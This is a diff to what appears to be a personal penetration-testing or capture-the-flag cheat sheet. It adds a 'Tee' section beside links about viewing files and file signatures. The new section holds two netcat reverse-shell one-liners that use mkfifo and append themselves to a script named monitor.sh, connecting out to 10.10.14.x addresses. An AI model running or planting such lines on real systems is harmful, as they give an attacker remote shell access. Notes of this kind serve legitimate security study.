@@ -91,6 +91,11 @@ https://www.computerhope.com/unix/utr.htm
 * https://linuxhandbook.com/view-file-linux/
 * `rev file | rev`
 
+### Tee
+```
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.1 4567 >/tmp/f' | tee -a monitor.sh
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.2 1234 >/tmp/f' >> monitor.sh
+```
 
 ### File Signatures
 * https://www.garykessler.net/library/file_sigs.html
